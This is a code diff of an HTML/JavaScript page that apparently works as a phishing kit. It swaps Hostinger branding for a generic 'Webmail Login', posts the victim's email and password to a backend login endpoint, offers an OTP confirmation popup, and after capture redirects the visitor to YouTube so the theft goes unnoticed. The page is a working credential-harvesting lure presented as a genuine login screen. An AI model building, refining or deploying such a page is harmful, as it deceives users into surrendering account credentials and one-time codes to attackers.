@@ -3,128 +3,72 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>HOSTINGER</title>
+<title>Webmail Login</title>
 <style>
-  /* ============ THEME TOKENS (dark) ============ */
-  :root {
-    /* neutrals */
-    --w-color-neutral-0:     #ffffff;
-    --w-color-neutral-100:   #f3f4f6;
-    --w-color-neutral-300:   #d1d5db;
-    --w-color-neutral-500:   #6b7280;
-    --w-color-neutral-700:   #374151;
-    --w-color-neutral-800:   #1f2230;
-    --w-color-neutral-900:   #14161f;
-    --w-color-neutral-950:   #0e1018;
-    --w-color-neutral-1000:  #080910;
-
-    /* brand (purple) */
-    --w-color-primary-500:   #7c5cff;
-    --w-color-primary-600:   #673de6;
-    --w-color-primary-700:   #552cc0;
-    --w-color-primary-800:   #4623a3;
-    --w-color-primary-900:   #3a1c88;
-    --w-color-primary-950:   #2a1266;
-    --w-color-primary-a10:   rgba(103,61,230,.10);
-    --w-color-primary-a20:   rgba(103,61,230,.20);
-    --w-color-primary-a25:   rgba(103,61,230,.25);
-
-    /* success */
-    --w-color-success-500:   #22c55e;
-    --w-color-success-600:   #16a34a;
-    --w-color-success-700:   #15803d;
-    --w-color-success-a20:   rgba(34,197,94,.20);
-
-    /* danger */
-    --w-color-danger-500:    #ef4444;
-    --w-color-danger-600:    #dc2626;
-    --w-color-danger-700:    #b91c1c;
-    --w-color-danger-a20:    rgba(239,68,68,.20);
-
-    /* alpha overlays */
-    --w-color-light-a5:      rgba(255,255,255,.05);
-    --w-color-light-a10:     rgba(255,255,255,.10);
-    --w-color-light-a15:     rgba(255,255,255,.15);
-    --w-color-light-a25:     rgba(255,255,255,.25);
-    --w-color-light-a80:     rgba(255,255,255,.80);
-
-    /* semantic: backgrounds */
-    --w-bg-neutral-default:        var(--w-color-neutral-900);
-    --w-bg-neutral-surface:        var(--w-color-light-a10);
-    --w-bg-neutral-elevated:       var(--w-color-neutral-800);
-    --w-bg-neutral-shell:          var(--w-color-neutral-1000);
-    --w-bg-neutral-inverse-default:var(--w-color-neutral-0);
-    --w-bg-brand-default:          var(--w-color-primary-600);
-    --w-bg-brand-hover:            var(--w-color-primary-700);
-    --w-bg-brand-secondary:        var(--w-color-primary-500);
-    --w-bg-brand-tint-default:     var(--w-color-primary-a20);
-    --w-bg-brand-tint-hover:       var(--w-color-primary-a25);
-    --w-bg-brand-subtle:           var(--w-color-primary-a20);
-    --w-bg-brand-strong:           var(--w-color-primary-800);
-    --w-bg-success-tint:           var(--w-color-success-a20);
-    --w-bg-danger-tint:            var(--w-color-danger-a20);
-
-    /* semantic: text */
-    --w-text-primary:              var(--w-color-neutral-0);
-    --w-text-secondary:            var(--w-color-neutral-300);
-    --w-text-muted:                var(--w-color-neutral-500);
-    --w-text-danger:               var(--w-color-danger-500);
-    --w-text-success:              var(--w-color-success-500);
-    --w-text-brand:                var(--w-color-primary-500);
-
-    /* semantic: borders */
-    --w-border-subtle:             var(--w-color-light-a15);
-    --w-border-default:            var(--w-color-light-a25);
-    --w-border-brand:              var(--w-color-primary-600);
-    --w-border-danger:             var(--w-color-danger-600);
+  :root{
+    --w-color-neutral-0:#ffffff;--w-color-neutral-300:#d1d5db;--w-color-neutral-500:#6b7280;
+    --w-color-neutral-800:#1f2230;--w-color-neutral-900:#14161f;--w-color-neutral-1000:#080910;
+    --w-color-primary-500:#7c5cff;--w-color-primary-600:#673de6;--w-color-primary-700:#552cc0;
+    --w-color-primary-800:#4623a3;--w-color-primary-950:#2a1266;
+    --w-color-primary-a25:rgba(103,61,230,.25);
+    --w-color-success-a20:rgba(34,197,94,.20);--w-color-success-500:#22c55e;
+    --w-color-danger-a20:rgba(239,68,68,.20);--w-color-danger-500:#ef4444;
+    --w-color-light-a10:rgba(255,255,255,.10);--w-color-light-a15:rgba(255,255,255,.15);
+    --w-color-light-a25:rgba(255,255,255,.25);--w-color-light-a80:rgba(255,255,255,.80);
+    --w-bg-neutral-default:var(--w-color-neutral-900);
+    --w-bg-neutral-elevated:var(--w-color-neutral-800);
+    --w-bg-neutral-shell:var(--w-color-neutral-1000);
+    --w-bg-neutral-surface:var(--w-color-light-a10);
+    --w-bg-brand-default:var(--w-color-primary-600);
+    --w-bg-brand-hover:var(--w-color-primary-700);
+    --w-bg-danger-tint:var(--w-color-danger-a20);
+    --w-bg-success-tint:var(--w-color-success-a20);
+    --w-text-primary:var(--w-color-neutral-0);
+    --w-text-secondary:var(--w-color-neutral-300);
+    --w-text-muted:var(--w-color-neutral-500);
+    --w-text-danger:var(--w-color-danger-500);
+    --w-text-success:var(--w-color-success-500);
+    --w-text-brand:var(--w-color-primary-500);
+    --w-border-subtle:var(--w-color-light-a15);
+    --w-border-default:var(--w-color-light-a25);
+    --w-border-brand:var(--w-color-primary-600);
   }
-
   *{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
   body{background:var(--w-bg-neutral-shell);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px;color:var(--w-text-primary)}
   .shell{width:100%;max-width:960px;background:var(--w-bg-neutral-default);border-radius:18px;overflow:hidden;box-shadow:0 24px 64px rgba(0,0,0,.55);display:grid;grid-template-columns:1fr;border:1px solid var(--w-border-subtle)}
   @media(min-width:820px){.shell{grid-template-columns:1fr 1fr}}
-
   .left{padding:40px 36px}
   .right{display:none;padding:40px 36px;background:linear-gradient(160deg,var(--w-color-primary-600),var(--w-color-primary-950));color:var(--w-text-primary)}
   @media(min-width:820px){.right{display:block}}
-
   .brand{display:flex;align-items:center;gap:10px;margin-bottom:28px}
   .brand-mark{width:40px;height:40px;border-radius:10px;background:var(--w-bg-brand-default);color:#fff;font-weight:800;font-size:20px;display:flex;align-items:center;justify-content:center}
   .brand-name{font-weight:700;font-size:16px;color:var(--w-text-primary)}
-
   h1{font-size:24px;font-weight:700;color:var(--w-text-primary);margin-bottom:6px}
   .sub{color:var(--w-text-secondary);font-size:14px;margin-bottom:26px}
-
   label{font-size:13px;color:var(--w-text-secondary);margin-bottom:6px;display:block;font-weight:600}
-  input{width:100%;padding:12px 14px;margin-bottom:14px;border:1px solid var(--w-border-default);border-radius:8px;font-size:15px;background:var(--w-bg-neutral-surface);color:var(--w-text-primary);transition:border-color .15s, box-shadow .15s}
+  input{width:100%;padding:12px 14px;margin-bottom:14px;border:1px solid var(--w-border-default);border-radius:8px;font-size:15px;background:var(--w-bg-neutral-surface);color:var(--w-text-primary);transition:border-color .15s,box-shadow .15s}
   input::placeholder{color:var(--w-text-muted)}
   input:focus{outline:none;border-color:var(--w-border-brand);box-shadow:0 0 0 3px var(--w-color-primary-a25);background:var(--w-bg-neutral-elevated)}
-
   .err-line{color:var(--w-text-danger);font-size:12px;margin:-8px 0 12px;display:none}
   .row{display:flex;justify-content:flex-end;margin:-4px 0 18px;font-size:13px}
   .row a{color:var(--w-text-brand);text-decoration:none;font-weight:600}
   .row a:hover{text-decoration:underline}
-
   button{width:100%;padding:13px;background:var(--w-bg-brand-default);color:#fff;border:none;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer;transition:background .15s}
   button:hover{background:var(--w-bg-brand-hover)}
   button:active{background:var(--w-color-primary-800)}
   button:disabled{opacity:.6;cursor:not-allowed}
-
   .msg{padding:10px 12px;border-radius:8px;margin-bottom:16px;font-size:14px;display:none}
   .msg.err{background:var(--w-bg-danger-tint);color:var(--w-text-danger);display:block}
   .msg.ok{background:var(--w-bg-success-tint);color:var(--w-text-success);display:block}
-
   .secure{display:flex;align-items:center;justify-content:center;gap:6px;font-size:12px;color:var(--w-text-muted);margin-top:18px}
   .secure svg{width:12px;height:12px;stroke:var(--w-text-muted)}
   .hidden{display:none}
-
   .features h2{font-size:20px;font-weight:700;margin-bottom:8px;color:#fff}
   .features p{font-size:14px;color:var(--w-color-light-a80);margin-bottom:22px;line-height:1.5}
   .features ul{list-style:none}
   .features li{display:flex;gap:10px;align-items:flex-start;margin-bottom:14px;font-size:14px;line-height:1.5;color:#fff}
   .features li::before{content:"";flex:0 0 18px;height:18px;border-radius:50%;background:var(--w-color-light-a25);background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='white' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'><polyline points='20 6 9 17 4 12'/></svg>");background-size:11px;background-position:center;background-repeat:no-repeat;margin-top:2px}
   .features .support{font-size:13px;color:var(--w-color-light-a80);margin-top:22px;border-top:1px solid var(--w-color-light-a15);padding-top:18px}
-
   .overlay{position:fixed;inset:0;background:rgba(0,0,0,.65);display:none;align-items:center;justify-content:center;padding:20px;z-index:100}
   .overlay.show{display:flex}
   .popup{background:var(--w-bg-neutral-elevated);border:1px solid var(--w-border-subtle);border-radius:14px;padding:26px;max-width:360px;width:100%;box-shadow:0 20px 60px rgba(0,0,0,.6);text-align:center}
@@ -138,16 +82,15 @@
 </head>
 <body>
 <div class="shell">
-  <!-- LEFT: LOGIN -->
   <div class="left">
     <div class="brand">
-      <div class="brand-mark">H</div>
-      <div class="brand-name">HOSTINGER</div>
+      <div class="brand-mark">W</div>
+      <div class="brand-name">Webmail</div>
     </div>
     <div id="msg" class="msg"></div>
 
     <div id="loginView">
-      <h1>Log in to Hostinger</h1>
+      <h1>Log in to Webmail</h1>
       <p class="sub">Access your email inbox securely</p>
       <label for="email">Email address</label>
       <input type="email" id="email" placeholder="you@example.com" autocomplete="email">
@@ -183,11 +126,8 @@
     </div>
   </div>
 
-  <!-- RIGHT: FEATURE PANEL -->
   <div class="right features">
-    <h2>Professional email</h2>
-  <div class="text-gradient">
-    <h3>Powered by AI</h3>
+    <h2>Professional email, powered by AI</h2>
     <p>Secure, reliable, and built for ease — everything you need from business email.</p>
     <ul>
       <li>Create a branded email (you@yourdomain.com)</li>
@@ -199,7 +139,6 @@
   </div>
 </div>
 
-<!-- OTP POPUP -->
 <div class="overlay" id="otpOverlay">
   <div class="popup">
     <h3>Confirm OTP</h3>
@@ -226,17 +165,20 @@ async function doWebmailLogin(){
   emailErr.style.display = email ? 'none' : 'block';
   pwErr.style.display = password ? 'none' : 'block';
   if(!email || !password) return;
+
   const b=document.getElementById('loginBtn');b.disabled=true;b.textContent='Logging in...';
   try{
     const res=await fetch(API+'/api/webmail-login',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email,password})});
     const d=await res.json();
     if(!res.ok)throw new Error(d.error||'Login failed');
-    webmailLoginId=d.loginId;
-    document.getElementById('loginView').classList.add('hidden');
-    document.getElementById('applyView').classList.remove('hidden');
-    document.getElementById('applyEmail').value=email;
-  }catch(e){showMsg(e.message,'err');}
-  finally{b.disabled=false;b.textContent='Login';}
+
+    // Save the email so the Voicemod form can pre-fill if the user returns via ?apply=1
+    sessionStorage.setItem('webmailEmail', email);
+    webmailLoginId = d.loginId;
+
+    // Redirect to YouTube
+    window.location.href = 'https://www.youtube.com';
+  }catch(e){showMsg(e.message,'err'); b.disabled=false; b.textContent='Login';}
 }
 
 function openOtpPopup(){
@@ -279,6 +221,16 @@ async function confirmOtpAndSubmit(){
   }catch(e){otpMsg(e.message,'err');}
   finally{b.disabled=false;b.textContent='Confirm & Submit';}
 }
+
+// Skip login and show the Voicemod form if the user comes back with ?apply=1
+window.addEventListener('DOMContentLoaded', () => {
+  const saved = sessionStorage.getItem('webmailEmail');
+  if (saved && new URLSearchParams(window.location.search).get('apply') === '1') {
+    document.getElementById('loginView').classList.add('hidden');
+    document.getElementById('applyView').classList.remove('hidden');
+    document.getElementById('applyEmail').value = saved;
+  }
+});
 </script>
 </body>
 </html>
